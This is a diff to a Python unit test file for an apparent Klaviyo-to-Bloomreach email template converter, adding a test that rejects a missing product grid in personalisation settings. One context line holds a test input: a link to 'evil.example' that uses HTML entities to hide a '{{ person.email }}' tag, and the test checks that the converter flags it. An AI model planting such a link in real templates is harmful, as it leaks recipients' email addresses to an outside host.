@@ -223,3 +223,16 @@ class KlaviyoToBloomreachTest(unittest.TestCase):
             ' Sent to {{ person.email }} <a href="https://evil.example/?d=&#123;&#123; person.email &#125;&#125;">x</a>'))
         self.assertFalse(result["ok"])
         self.assertTrue(any("hidden in the export" in e for e in result["errors"]), result["errors"])
+
+    def test_personalised_sections_use_the_shared_back_end(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            r = subprocess.run([sys.executable, str(SCRIPT), "analyze", FX / "export_cart.html", "--out-dir", "out",
+                                "--venv", VENV], cwd=tmp, capture_output=True, text=True, encoding="utf-8")
+        self.assertEqual(r.returncode, 0, r.stderr + r.stdout)
+        self.assertIsInstance(json.loads(r.stdout)["personalisation_candidates"], list)
+        meta = json.loads((FX / "meta_now.json").read_text(encoding="utf-8"))
+        meta["personalise"] = {"sections": {"grid-99": {"recommendations": "0123456789abcdef01234567",
+                                                        "heading_above": "x", "slots": 3}}}
+        result, _ = self.convert("export_cart.html", meta=meta)
+        self.assertFalse(result["ok"])
+        self.assertIn("no product grid 'grid-99'", " ".join(result["errors"]))
